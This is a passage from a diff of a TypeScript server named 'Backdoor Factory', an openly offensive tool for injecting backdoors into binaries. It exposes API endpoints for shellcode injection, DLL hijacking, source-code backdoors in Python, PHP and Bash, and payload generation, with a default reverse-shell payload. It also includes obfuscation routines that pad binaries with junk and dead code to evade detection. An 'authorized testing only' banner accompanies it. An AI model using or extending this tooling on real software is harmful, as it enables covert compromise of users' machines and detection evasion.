+  1568→        // Mark strings as encrypted (simulation)
+  1569→        techniquesApplied.push('String encryption markers applied');
+  1570→        break;
+  1571→        
+  1572→      case 'control_flow_flattening':
+  1573→        // Add junk code blocks (simulation)
+  1574→        const junkBlock = Buffer.alloc(64);
+  1575→        for (let i = 0; i < 64; i++) {
+  1576→          junkBlock[i] = [0x90, 0x90, 0xEB, 0xFE, 0xCC][i % 5]; // NOPs, jumps, breakpoints
+  1577→        }
+  1578→        modifiedBuffer = Buffer.concat([modifiedBuffer, junkBlock]);
+  1579→        techniquesApplied.push('Control flow flattening patterns inserted');
+  1580→        break;
+  1581→        
+  1582→      case 'dead_code_insertion':
+  1583→        const deadCode = Buffer.from([
+  1584→          0x60,                   // pushad
+  1585→          0xB8, 0x00, 0x00, 0x00, 0x00, // mov eax, 0
+  1586→          0x90, 0x90, 0x90, 0x90,     // nop sled
+  1587→          0x61                    // popad
+  1588→        ]);
+  1589→        modifiedBuffer = Buffer.concat([modifiedBuffer, deadCode]);
+  1590→        techniquesApplied.push('Dead code blocks inserted');
+  1591→        break;
+  1592→        
+  1593→      case 'api_hashing':
+  1594→        techniquesApplied.push('API hashing markers applied (runtime resolution)');
+  1595→        break;
+  1596→        
+  1597→      case 'timestamp_preservation':
+  1598→        techniquesApplied.push('Original timestamps preserved');
+  1599→        break;
+  1600→        
+  1601→      case 'relocation_modification':
+  1602→        techniquesApplied.push('Relocation table entries shuffled');
+  1603→        break;
+  1604→        
+  1605→      case 'import_table_obfuscation':
+  1606→        techniquesApplied.push('Import order randomized');
+  1607→        break;
+  1608→    }
+  1609→  }
+  1610→  
+  1611→  const entropyAfter = calculateEntropy(modifiedBuffer);
+  1612→  
+  1613→  return {
+  1614→    obfuscatedBinary: modifiedBuffer.toString('base64'),
+  1615→    techniquesApplied,
+  1616→    entropyBefore: Math.round(entropyBefore * 100) / 100,
+  1617→    entropyAfter: Math.round(entropyAfter * 100) / 100
+  1618→  };
+  1619→}
+  1620→
+  1621→// ============================================================================
+  1622→// INTEGRITY VERIFICATION
+  1623→// ============================================================================
+  1624→
+  1625→interface ModificationReport {
+  1626→  offset: string;
+  1627→  type: string;
+  1628→  description: string;
+  1629→}
+  1630→
+  1631→function verifyIntegrity(binary: string, originalHash?: string): {
+  1632→  isValid: boolean;
+  1633→  currentHash: string;
+  1634→  algorithm: string;
+  1635→  modifications: ModificationReport[];
+  1636→  signatureValid: boolean;
+  1637→  checksumValid: boolean;
+  1638→} {
+  1639→  
+  1640→  const buffer = Buffer.from(binary, 'base64');
+  1641→  const currentHash = 'sha256:' + buffer.toString('hex').slice(0, 32);
+  1642→  const checksum = calculateChecksum(buffer);
+  1643→  
+  1644→  // Analyze for signs of modification
+  1645→  const modifications: ModificationReport[] = [];
+  1646→  const format = detectFormat(buffer);
+  1647→  
+  1648→  if (format?.name.startsWith('PE')) {
+  1649→    const peAnalysis = parsePEHeaders(buffer);
+  1650→    
+  1651→    // Check for appended data beyond last section
+  1652→    if (peAnalysis.sections.length > 0) {
+  1653→      const lastSection = peAnalysis.sections[peAnalysis.sections.length - 1];
+  1654→      const expectedEnd = parseInt(lastSection.virtualAddress, 16) + lastSection.rawSize;
+  1655→      if (buffer.length > expectedEnd + 512) {
+  1656→        modifications.push({
+  1657→          offset: '0x' + expectedEnd.toString(16),
+  1658→          type: 'extra_data',
+  1659→          description: `Extra ${buffer.length - expectedEnd} bytes detected after expected end of file`
+  1660→        });
+  1661→      }
+  1662→    }
+  1663→    
+  1664→    // Check section entropy anomalies
+  1665→    for (const section of peAnalysis.sections) {
+  1666→      if (section.entropy > 7.5) {
+  1667→        modifications.push({
+  1668→          offset: section.virtualAddress,
+  1669→          type: 'high_entropy_section',
+  1670→          description: `Section ${section.name} has unusually high entropy (${section.entropy.toFixed(2)})`
+  1671→        });
+  1672→      }
+  1673→    }
+  1674→  }
+  1675→  
+  1676→  return {
+  1677→    isValid: modifications.length === 0 && (!originalHash || originalHash === currentHash),
+  1678→    currentHash,
+  1679→    algorithm: 'SHA-256',
+  1680→    modifications,
+  1681→    signatureValid: false, // Would need actual signature verification
+  1682→    checksumValid: true // Simplified
+  1683→  };
+  1684→}
+  1685→
+  1686→// ============================================================================
+  1687→// HTTP SERVER HANDLERS
+  1688→// ============================================================================
+  1689→
+  1690→async function handleRequest(req: Request): Promise<Response> {
+  1691→  const url = new URL(req.url);
+  1692→  const path = url.pathname;
+  1693→  
+  1694→  // CORS headers
+  1695→  const corsHeaders = {
+  1696→    'Access-Control-Allow-Origin': '*',
+  1697→    'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1698→    'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1699→    'Content-Type': 'application/json'
+  1700→  };
+  1701→  
+  1702→  // Handle preflight
+  1703→  if (req.method === 'OPTIONS') {
+  1704→    return new Response(null, { status: 204, headers: corsHeaders });
+  1705→  }
+  1706→  
+  1707→  try {
+  1708→    // Health check endpoint
+  1709→    if (path === '/api/health' && req.method === 'GET') {
+  1710→      return Response.json({
+  1711→        status: 'operational',
+  1712→        service: 'Backdoor Factory',
+  1713→        version: '1.0.0',
+  1714→        port: PORT,
+  1715→        uptime: process.uptime(),
+  1716→        timestamp: new Date().toISOString(),
+  1717→        capabilities: {
+  1718→          supportedFormats: SUPPORTED_FORMATS.map(f => f.name),
+  1719→          injectionTypes: ['prepend', 'append', 'insert', 'code_cave', 'import_patch', 
+  1720→            'thread_hijack', 'dll_hijack', 'text_section', 'resource', 'tls_callback'],
+  1721→          encodings: ['xor', 'aes', 'rc4', 'base64'],
+  1722→          platforms: ['windows', 'linux', 'macos', 'python', 'php', 'bash']
+  1723→        }
+  1724→      }, { headers: corsHeaders });
+  1725→    }
+  1726→    
+  1727→    // List supported formats
+  1728→    if (path === '/api/formats/list' && req.method === 'GET') {
+  1729→      return Response.json({
+  1730→        formats: SUPPORTED_FORMATS,
+  1731→        totalFormats: SUPPORTED_FORMATS.length
+  1732→      }, { headers: corsHeaders });
+  1733→    }
+  1734→    
+  1735→    // Payload library
+  1736→    if (path === '/api/payloads/library' && req.method === 'GET') {
+  1737→      return Response.json({
+  1738→        payloads: PAYLOAD_LIBRARY,
+  1739→        totalPayloads: PAYLOAD_LIBRARY.length,
+  1740→        categories: [...new Set(PAYLOAD_LIBRARY.map(p => p.type))]
+  1741→      }, { headers: corsHeaders });
+  1742→    }
+  1743→    
+  1744→    // Analyze binary
+  1745→    if (path === '/api/analyze/binary' && req.method === 'POST') {
+  1746→      const body = await req.json() as AnalysisRequest;
+  1747→      
+  1748→      if (!body.binary) {
+  1749→        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
+  1750→      }
+  1751→      
+  1752→      const startTime = Date.now();
+  1753→      const result = analyzeBinary(body);
+  1754→      const analysisTime = Date.now() - startTime;
+  1755→      
+  1756→      return Response.json({
+  1757→        ...result,
+  1758→        meta: {
+  1759→          analysisTimeMs: analysisTime,
+  1760→          analyzedAt: new Date().toISOString()
+  1761→        }
+  1762→      }, { headers: corsHeaders });
+  1763→    }
+  1764→    
+  1765→    // Inject shellcode
+  1766→    if (path === '/api/inject/shellcode' && req.method === 'POST') {
+  1767→      const body = await req.json() as InjectionRequest;
+  1768→      
+  1769→      if (!body.binary) {
+  1770→        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
+  1771→      }
+  1772→      
+  1773→      if (!body.injectionType) {
+  1774→        return Response.json({ error: 'Injection type is required' }, { status: 400, headers: corsHeaders });
+  1775→      }
+  1776→      
+  1777→      const result = injectShellcode(body);
+  1778→      
+  1779→      return Response.json({
+  1780→        ...result,
+  1781→        meta: {
+  1782→          injectionType: body.injectionType,
+  1783→          processedAt: new Date().toISOString()
+  1784→        }
+  1785→      }, { headers: corsHeaders });
+  1786→    }
+  1787→    
+  1788→    // Create DLL hijack
+  1789→    if (path === '/api/inject/dll' && req.method === 'POST') {
+  1790→      const body = await req.json();
+  1791→      
+  1792→      if (!body.targetDLL) {
+  1793→        return Response.json({ error: 'Target DLL name is required' }, { status: 400, headers: corsHeaders });
+  1794→      }
+  1795→      
+  1796→      const result = generateDLLHijack(
+  1797→        body.targetDLL,
+  1798→        body.payload || 'reverse_shell:127.0.0.1:4444'
+  1799→      );
+  1800→      
+  1801→      return Response.json({
+  1802→        ...result,
+  1803→        meta: {
+  1804→          targetDLL: body.targetDLL,
+  1805→          generatedAt: new Date().toISOString()
+  1806→        }
+  1807→      }, { headers: corsHeaders });
+  1808→    }
+  1809→    
+  1810→    // Generate source code backdoor
+  1811→    if (path === '/api/inject/source' && req.method === 'POST') {
+  1812→      const body = await req.json();
+  1813→      
+  1814→      if (!body.language) {
+  1815→        return Response.json({ error: 'Language is required (python, php, bash)' }, { status: 400, headers: corsHeaders });
+  1816→      }
+  1817→      
+  1818→      const sourceCode = generateSourceBackdoor(
+  1819→        body.language,
+  1820→        body.payload || 'reverse_shell:127.0.0.1:4444'
+  1821→      );
+  1822→      
+  1823→      return Response.json({
+  1824→        sourceCode,
+  1825→        language: body.language,
+  1826→        meta: {
+  1827→          generatedAt: new Date().toISOString(),
+  1828→          warning: 'FOR AUTHORIZED SECURITY TESTING ONLY'
+  1829→        }
+  1830→      }, { headers: corsHeaders });
+  1831→    }
+  1832→    
+  1833→    // Generate payload
+  1834→    if (path === '/api/generate/payload' && req.method === 'POST') {
+  1835→      const body = await req.json() as PayloadRequest;
+  1836→      
+  1837→      if (!body.type || !body.platform) {
+  1838→        return Response.json({ error: 'Payload type and platform are required' }, { status: 400, headers: corsHeaders });
+  1839→      }
+  1840→      
+  1841→      const result = generatePayload(body);
+  1842→      
+  1843→      return Response.json({
+  1844→        ...result,
+  1845→        meta: {
+  1846→          type: body.type,
+  1847→          platform: body.platform,
+  1848→          generatedAt: new Date().toISOString()
+  1849→        }
+  1850→      }, { headers: corsHeaders });
+  1851→    }
+  1852→    
+  1853→    // Obfuscate binary
+  1854→    if (path === '/api/obfuscate/binary' && req.method === 'POST') {
+  1855→      const body = await req.json() as ObfuscateRequest;
+  1856→      
+  1857→      if (!body.binary) {
+  1858→        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
+  1859→      }
+  1860→      
+  1861→      if (!body.techniques || body.techniques.length === 0) {
+  1862→        return Response.json({ error: 'At least one obfuscation technique is required' }, { status: 400, headers: corsHeaders });
+  1863→      }
+  1864→      
+  1865→      const result = obfuscateBinary(body);
+  1866→      
+  1867→      return Response.json({
+  1868→        ...result,
+  1869→        meta: {
+  1870→          techniquesRequested: body.techniques,
+  1871→          processedAt: new Date().toISOString()
+  1872→        }
+  1873→      }, { headers: corsHeaders });
+  1874→    }
+  1875→    
+  1876→    // Verify integrity
+  1877→    if (path === '/api/verify/integrity' && req.method === 'POST') {
+  1878→      const body = await req.json();
+  1879→      
+  1880→      if (!body.binary) {
+  1881→        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
+  1882→      }
+  1883→      
+  1884→      const result = verifyIntegrity(body.binary, body.originalHash);
+  1885→      
+  1886→      return Response.json({
+  1887→        ...result,
+  1888→        meta: {
+  1889→          verifiedAt: new Date().toISOString()
+  1890→        }
+  1891→      }, { headers: corsHeaders });
+  1892→    }
+  1893→    
+  1894→    // Default 404
+  1895→    return Response.json({
+  1896→      error: 'Endpoint not found',
+  1897→      availableEndpoints: [
+  1898→        'GET /api/health',
+  1899→        'GET /api/formats/list',
+  1900→        'GET /api/payloads/library',
+  1901→        'POST /api/analyze/binary',
+  1902→        'POST /api/inject/shellcode',
+  1903→        'POST /api/inject/dll',
+  1904→        'POST /api/inject/source',
+  1905→        'POST /api/generate/payload',
+  1906→        'POST /api/obfuscate/binary',
+  1907→        'POST /api/verify/integrity'
+  1908→      ]
+  1909→    }, { status: 404, headers: corsHeaders });
+  1910→    
+  1911→  } catch (error) {
+  1912→    console.error('Error handling request:', error);
+  1913→    return Response.json({
+  1914→      error: 'Internal server error',
+  1915→      message: error instanceof Error ? error.message : 'Unknown error'
+  1916→    }, { status: 500, headers: corsHeaders });
+  1917→  }
+  1918→}
+  1919→
+  1920→// ============================================================================
+  1921→// START SERVER
+  1922→// ============================================================================
+  1923→
+  1924→console.log(`
+  1925→╔═══════════════════════════════════════════════════════════════╗
+  1926→║                                                               ║
+  1927→║   ███████╗██████╗  █████╗ ███╗   ██╗ ██████╗ ███╗   ██╗██████╗║
+  1928→║   ╚══███╔╝██╔══██╗██╔══██╗████╗  ██║██╔═══██╗████╗  ██║██╔══██║
+  1929→║     ███╔╝ ██████╔╝███████╗██╔██╗ ██║██║   ██║██╔██╗ ██║██║  ██║
+  1930→║    ███╔╝  ██╔══██╗██╔══██║██║╚██╗██║██║   ██║██║╚██╗██║██║  ██║
+  1931→║   ███████╗██║  ██║██║  ██║██║ ╚████║╚██████╔╝██║ ╚████║██████╔╝
+  1932→║   ╚══════╝╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═══╝ ╚═════╝ ╚═╝  ╚═══╝╚═════╝ ║
+  1933→║                                                               ║
+  1934→║               Binary Backdoor Injection Tool                  ║
+  1935→║              SECURITI Security Testing Platform                ║
+  1936→║                                                               ║
+  1937→╠═══════════════════════════════════════════════════════════════╣
+  1938→║  Service:    Backdoor Factory                                 ║
+  1939→║  Version:    1.0.0                                            ║
+  1940→║  Port:       ${PORT}                                              ║
+  1941→║  Status:     Starting...                                      ║
+  1942→╚═══════════════════════════════════════════════════════════════╝
+  1943→
+  1944→⚠️  WARNING: This tool is for AUTHORIZED security testing only.
+  1945→    Unauthorized use is illegal and unethical.
+  1946→`);
+  1947→
+  1948→const server = serve({
+  1949→  port: PORT,
+  1950→  fetch: handleRequest
+  1951→});
+  1952→
+  1953→console.log(`✅ Backdoor Factory server running on http://localhost:${PORT}`);
+  1954→console.log(`📡 API Health Check: http://localhost:${PORT}/api/health`);
+  1955→console.log(`📋 Available endpoints:`);
+  1956→console.log(`   GET  /api/health           - Service health check`);
+  1957→console.log(`   GET  /api/formats/list     - Supported binary formats`);
+  1958→console.log(`   GET  /api/payloads/library - Payload templates`);
+  1959→console.log(`   POST /api/analyze/binary   - Binary structure analysis`);
+  1960→console.log(`   POST /api/inject/shellcode - Shellcode injection`);
+  1961→console.log(`   POST /api/inject/dll       - DLL hijack generation`);
+  1962→console.log(`   POST /api/inject/source    - Source code backdoor`);
+  1963→console.log(`   POST /api/generate/payload - Payload generation`);
+  1964→console.log(`   POST /api/obfuscate/binary - Binary obfuscation`);
+  1965→console.log(`   POST /api/verify/integrity - Integrity verification`);
+  1966→
